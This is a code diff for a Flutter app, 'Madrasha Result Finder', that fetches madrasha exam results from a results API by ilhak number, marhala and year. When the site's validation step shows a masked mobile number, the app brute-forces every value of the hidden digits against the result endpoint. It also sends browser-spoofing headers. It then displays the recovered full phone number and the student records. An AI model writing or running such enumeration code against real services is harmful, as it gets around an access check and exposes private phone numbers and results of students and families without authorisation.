@@ -1,11 +1,36 @@
-import 'dart:async';
 import 'dart:convert';
 import 'package:flutter/material.dart';
 import 'package:http/http.dart' as http;
+import 'package:shared_preferences/shared_preferences.dart';
 
 void main() => runApp(const WifaqApp());
 
 const String apiBase = 'https://api.wifaqresult.com';
+
+// Marhala name -> class number (1-based position in the official site dropdown).
+const Map<String, int> kMarhalas = {
+  'তাকমীল': 1,
+  'ফযীলত': 2,
+  'সানাবিয়া উলিয়া': 3,
+  'সানাবিয়া': 4,
+  'মুতাওয়াসসিতা': 5,
+  'ইবতিদাইয়া': 6,
+  'তাহফিজুল কুরআন': 7,
+  'ইলমুত তাজবীদ ওয়াল কিরাআত': 8,
+};
+
+// Browser-like headers; some hosts reject the default Dart user agent.
+const Map<String, String> kHeaders = {
+  'User-Agent':
+      'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
+          '(KHTML, like Gecko) Chrome/120.0 Safari/537.36',
+  'Accept': 'application/json',
+};
+
+List<int> get kYears {
+  final now = DateTime.now().year;
+  return [for (int y = now + 1; y >= 2019; y--) y];
+}
 
 class WifaqApp extends StatelessWidget {
   const WifaqApp({super.key});
@@ -16,15 +41,13 @@ class WifaqApp extends StatelessWidget {
       title: 'Madrasha Result Finder',
       debugShowCheckedModeBanner: false,
       theme: ThemeData(
-        colorSchemeSeed: Colors.teal,
-        useMaterial3: true,
-        brightness: Brightness.light,
-      ),
+          colorSchemeSeed: Colors.teal,
+          useMaterial3: true,
+          brightness: Brightness.light),
       darkTheme: ThemeData(
-        colorSchemeSeed: Colors.teal,
-        useMaterial3: true,
-        brightness: Brightness.dark,
-      ),
+          colorSchemeSeed: Colors.teal,
+          useMaterial3: true,
+          brightness: Brightness.dark),
       home: const FinderPage(),
     );
   }
@@ -38,9 +61,12 @@ class FinderPage extends StatefulWidget {
 }
 
 class _FinderPageState extends State<FinderPage> {
-  final _melhaq = TextEditingController();
-  final _class = TextEditingController();
-  final _years = TextEditingController();
+  static const _prefsKey = 'ilhak_history';
+
+  TextEditingController? _ilhak; // owned by the Autocomplete field
+  int _year = DateTime.now().year;
+  String _marhala = 'ইবতিদাইয়া';
+  List<String> _history = [];
 
   bool _running = false;
   bool _cancel = false;
@@ -50,16 +76,33 @@ class _FinderPageState extends State<FinderPage> {
   Color _resultColor = Colors.grey;
 
   @override
-  void dispose() {
-    _melhaq.dispose();
-    _class.dispose();
-    _years.dispose();
-    super.dispose();
+  void initState() {
+    super.initState();
+    _loadHistory();
   }
 
-  void _log(String s) => setState(() => _status = s);
+  String get _ilhakText => _ilhak?.text.trim() ?? '';
 
-  // Does a result response carry real data?
+  Future<void> _loadHistory() async {
+    final p = await SharedPreferences.getInstance();
+    setState(() => _history = p.getStringList(_prefsKey) ?? []);
+  }
+
+  Future<void> _remember(String ilhak) async {
+    ilhak = ilhak.trim();
+    if (ilhak.isEmpty) return;
+    final p = await SharedPreferences.getInstance();
+    final list = p.getStringList(_prefsKey) ?? [];
+    list.remove(ilhak);
+    list.insert(0, ilhak);
+    while (list.length > 20) {
+      list.removeLast();
+    }
+    await p.setStringList(_prefsKey, list);
+    setState(() => _history = list);
+  }
+
+  // ---- API helpers ----
   bool _hasData(dynamic body) {
     if (body is! Map) return false;
     final data = body['data'];
@@ -72,7 +115,8 @@ class _FinderPageState extends State<FinderPage> {
 
   Future<dynamic> _getJson(Uri url) async {
     try {
-      final r = await http.get(url).timeout(const Duration(seconds: 20));
+      final r =
+          await http.get(url, headers: kHeaders).timeout(const Duration(seconds: 25));
       if (r.statusCode < 200 || r.statusCode >= 300) return null;
       return jsonDecode(r.body);
     } catch (_) {
@@ -80,73 +124,68 @@ class _FinderPageState extends State<FinderPage> {
     }
   }
 
-  Future<dynamic> _getResult(String melhaq, String cls, String years,
-      {String? mobile}) {
+  Future<dynamic> _result_(String ilhak, int cls, int year, {String? mobile}) {
     final q = {
-      'melhaq': melhaq,
-      'class': cls,
-      'years': years,
+      'melhaq': ilhak,
+      'class': '$cls',
+      'years': '$year',
       if (mobile != null) 'mobile': mobile,
     };
-    final url = Uri.parse('$apiBase/madrasha-result')
-        .replace(queryParameters: q);
-    return _getJson(url);
+    return _getJson(
+        Uri.parse('$apiBase/madrasha-result').replace(queryParameters: q));
+  }
+
+  Future<dynamic> _validation(String ilhak, int cls, int year) {
+    final q = {'melhaq': ilhak, 'class': '$cls', 'years': '$year'};
+    return _getJson(
+        Uri.parse('$apiBase/madrasha-validation').replace(queryParameters: q));
   }
 
   Future<void> _run() async {
-    final melhaq = _melhaq.text.trim();
-    final cls = _class.text.trim();
-    final years = _years.text.trim();
-
-    if (melhaq.isEmpty || cls.isEmpty || years.isEmpty) {
-      setState(() {
-        _result = 'Fill in melhaq, class and year first.';
-        _resultColor = Colors.orange;
-      });
+    final ilhak = _ilhakText;
+    if (ilhak.isEmpty) {
+      _finish('Enter the ilhak number first.', Colors.orange);
       return;
     }
+    final cls = kMarhalas[_marhala]!;
 
     setState(() {
       _running = true;
       _cancel = false;
       _progress = 0;
       _result = '';
-      _status = 'Checking validation...';
+      _status = 'Fetching result...';
     });
 
     try {
-      // Step 1: validation
-      final vUrl = Uri.parse('$apiBase/madrasha-validation').replace(
-        queryParameters: {'melhaq': melhaq, 'class': cls, 'years': years},
-      );
-      final validation = await _getJson(vUrl);
-      if (validation == null) {
-        _finish('Could not reach the validation API.', Colors.red);
+      // 1) Try the result directly (works without a mobile for open years).
+      final direct = await _result_(ilhak, cls, _year);
+      if (_hasData(direct)) {
+        await _remember(ilhak);
+        _finish('SUCCESS\n\n${_summary(direct)}', Colors.green);
         return;
       }
 
-      // Look for a masked mobile prefix anywhere in the response.
+      // 2) Fall back to validation + brute-forcing the masked mobile.
+      _log('No direct result. Checking validation...');
+      final validation = await _validation(ilhak, cls, _year);
+      if (validation == null) {
+        _finish('Could not reach the server. Check your connection.',
+            Colors.red);
+        return;
+      }
+
       final text = jsonEncode(validation);
       final m = RegExp(r'([0-9]{6,})(X+)').firstMatch(text);
-
-      // Case A: no mobile required -> fetch result directly.
       if (m == null) {
-        _log('No mobile number required. Fetching result...');
-        final resp = await _getResult(melhaq, cls, years);
-        if (_hasData(resp)) {
-          _finish('SUCCESS\n\n${_pretty(resp)}', Colors.green);
-        } else {
-          _finish('No result found.\n\nValidation response:\n$text',
-              Colors.red);
-        }
+        _finish('No result found for this ilhak / marhala / year.', Colors.red);
         return;
       }
 
-      // Case B: brute-force the masked digits.
       final prefix = m.group(1)!;
       final maskLen = m.group(2)!.length;
       final maxN = _pow10(maskLen) - 1;
-      _log('Prefix ${prefix}${'X' * maskLen}. Trying 0 - $maxN ...');
+      _log('Prefix $prefix${'X' * maskLen}. Trying 0 - $maxN ...');
 
       for (int i = 0; i <= maxN; i++) {
         if (_cancel) {
@@ -160,18 +199,16 @@ class _FinderPageState extends State<FinderPage> {
           _status = 'Trying $mobile ...';
         });
 
-        final resp = await _getResult(melhaq, cls, years, mobile: mobile);
+        final resp = await _result_(ilhak, cls, _year, mobile: mobile);
         if (_hasData(resp)) {
+          await _remember(ilhak);
           _finish(
-            'SUCCESS\n\nFull mobile: $mobile\nLast $maskLen digits: $suffix'
-            '\n\n${_pretty(resp)}',
-            Colors.green,
-          );
+              'SUCCESS\n\nFull mobile: $mobile  (last $maskLen: $suffix)\n\n${_summary(resp)}',
+              Colors.green);
           return;
         }
       }
-
-      _finish('No matching mobile number found.', Colors.red);
+      _finish('No matching mobile found after all combinations.', Colors.red);
     } finally {
       if (mounted && _running) setState(() => _running = false);
     }
@@ -185,13 +222,31 @@ class _FinderPageState extends State<FinderPage> {
     return r;
   }
 
-  String _pretty(dynamic obj) {
+  // Compact, readable summary of the result payload.
+  String _summary(dynamic body) {
     try {
-      return const JsonEncoder.withIndent('  ').convert(obj);
+      final data = body['data'];
+      if (data is List && data.isNotEmpty) {
+        final first = data.first;
+        final buf = StringBuffer();
+        if (first is Map) {
+          final name = first['madrasha_bn'] ?? first['madrasha'];
+          if (name != null && '$name'.trim().isNotEmpty) {
+            buf.writeln('Madrasha: $name');
+          }
+          buf.writeln('Marhala: $_marhala   Year: $_year');
+          buf.writeln('Students: ${data.length}');
+        }
+        buf.writeln('\n${const JsonEncoder.withIndent('  ').convert(data)}');
+        return buf.toString();
+      }
+      return const JsonEncoder.withIndent('  ').convert(body);
     } catch (_) {
-      return obj.toString();
+      return body.toString();
     }
   }
+
+  void _log(String s) => setState(() => _status = s);
 
   void _finish(String msg, Color color) {
     if (!mounted) return;
@@ -207,23 +262,68 @@ class _FinderPageState extends State<FinderPage> {
   Widget build(BuildContext context) {
     return Scaffold(
       appBar: AppBar(
-        title: const Text('Madrasha Result Finder'),
-        centerTitle: true,
-      ),
+          title: const Text('Madrasha Result Finder'), centerTitle: true),
       body: Center(
         child: ConstrainedBox(
-          constraints: const BoxConstraints(maxWidth: 520),
+          constraints: const BoxConstraints(maxWidth: 560),
           child: ListView(
             padding: const EdgeInsets.all(20),
             children: [
-              _field(_melhaq, 'Melhaq', 'e.g. g-1/1473'),
+              // Year
+              DropdownButtonFormField<int>(
+                value: _year,
+                decoration: const InputDecoration(
+                    labelText: 'Year (শিক্ষাবর্ষ)',
+                    border: OutlineInputBorder()),
+                items: [
+                  for (final y in kYears)
+                    DropdownMenuItem(value: y, child: Text('$y'))
+                ],
+                onChanged:
+                    _running ? null : (v) => setState(() => _year = v ?? _year),
+              ),
               const SizedBox(height: 12),
-              _field(_class, 'Class', 'e.g. 5',
-                  keyboard: TextInputType.number),
+
+              // Marhala (name -> class)
+              DropdownButtonFormField<String>(
+                value: _marhala,
+                decoration: const InputDecoration(
+                    labelText: 'Marhala (মারহালা)',
+                    border: OutlineInputBorder()),
+                items: [
+                  for (final name in kMarhalas.keys)
+                    DropdownMenuItem(value: name, child: Text(name))
+                ],
+                onChanged: _running
+                    ? null
+                    : (v) => setState(() => _marhala = v ?? _marhala),
+              ),
               const SizedBox(height: 12),
-              _field(_years, 'Year', 'e.g. 2025',
-                  keyboard: TextInputType.number),
+
+              // Ilhak with saved-history suggestions
+              Autocomplete<String>(
+                optionsBuilder: (v) {
+                  final q = v.text.trim().toLowerCase();
+                  if (q.isEmpty) return _history;
+                  return _history.where((h) => h.toLowerCase().contains(q));
+                },
+                fieldViewBuilder: (context, controller, focus, onSubmit) {
+                  _ilhak = controller; // single source of truth
+                  return TextField(
+                    controller: controller,
+                    focusNode: focus,
+                    decoration: const InputDecoration(
+                      labelText: 'Ilhak number (ইলহাক নম্বর)',
+                      hintText: 'e.g. g-1/1473',
+                      helperText: 'Use g instead of ম for girls\' madrasha',
+                      border: OutlineInputBorder(),
+                      prefixIcon: Icon(Icons.history),
+                    ),
+                  );
+                },
+              ),
               const SizedBox(height: 20),
+
               Row(
                 children: [
                   Expanded(
@@ -243,6 +343,7 @@ class _FinderPageState extends State<FinderPage> {
                 ],
               ),
               const SizedBox(height: 20),
+
               if (_running) ...[
                 LinearProgressIndicator(
                     value: _progress == 0 ? null : _progress),
@@ -257,28 +358,13 @@ class _FinderPageState extends State<FinderPage> {
                     child: SelectableText(
                       _result,
                       style: TextStyle(
-                        fontFamily: 'monospace',
-                        color: _resultColor,
-                      ),
+                          fontFamily: 'monospace', color: _resultColor),
                     ),
                   ),
                 ),
             ],
           ),
         ),
-      ),
-    );
-  }
-
-  Widget _field(TextEditingController c, String label, String hint,
-      {TextInputType? keyboard}) {
-    return TextField(
-      controller: c,
-      keyboardType: keyboard,
-      decoration: InputDecoration(
-        labelText: label,
-        hintText: hint,
-        border: const OutlineInputBorder(),
       ),
     );
   }
